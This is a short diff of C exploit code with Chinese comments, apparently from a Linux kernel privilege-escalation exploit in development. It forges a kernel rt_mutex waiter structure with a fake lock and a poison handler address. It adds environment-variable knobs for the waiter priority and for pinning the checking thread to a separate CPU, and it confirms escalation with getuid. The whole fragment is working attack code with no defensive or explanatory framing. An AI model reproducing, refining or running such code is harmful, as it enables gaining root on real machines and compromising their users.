@@ -2785,7 +2785,8 @@ static void stamp_waiter(void)
             *(uint64_t *)(buf + 0x80 + 0x30) = getenv("G12_WTASK_ZERO")
                 ? 0 : (uint64_t)g_task;                       /* ★A588: waiter.task（0 = 不锁外部 task 的 pi_lock） */
             *(uint64_t *)(buf + 0x80 + 0x38) = _lk2;              /* waiter.lock = 假锁 */
-            *(uint32_t *)(buf + 0x80 + 0x40) = 110;               /* waiter.prio */
+            *(uint32_t *)(buf + 0x80 + 0x40) = getenv("G12_WPRIO")
+                ? (uint32_t)atoi(getenv("G12_WPRIO")) : 110;      /* ★A591: waiter.prio（与 task->prio 相等可跳过 requeue） */
             *(uint64_t *)(buf + 0x80 + 0x48) = 0;
             *(uint64_t *)(buf + 0xC8) = 0xdead0000dead0000ULL;    /* handler = 毒 PC */
             *(uint64_t *)(buf + 0xD0) = 0;                        /* err_handler */
@@ -3859,6 +3860,9 @@ static int run_stage(uint64_t pc, uint64_t right)
         printf("[pause] released\n"); fflush(stdout);
     }
     if (getenv("G12_TRIG_THREAD")) {
+        /* ★A591: 把 main（取证方）放到与触发线程**不同的** CPU —— 链若在触发线程上挂死，
+         * 其他 CPU 仍能运行，取证就能落盘。 */
+        if (getenv("G12_PIN_CPU")) pin_cpu(3);
         /* ★A580: 独立线程触发；main 等 write 落地后自己 getuid 取证 */
         pthread_t _th2;
         if (pthread_create(&_th2, 0, trig_thread_fn, 0) == 0) {
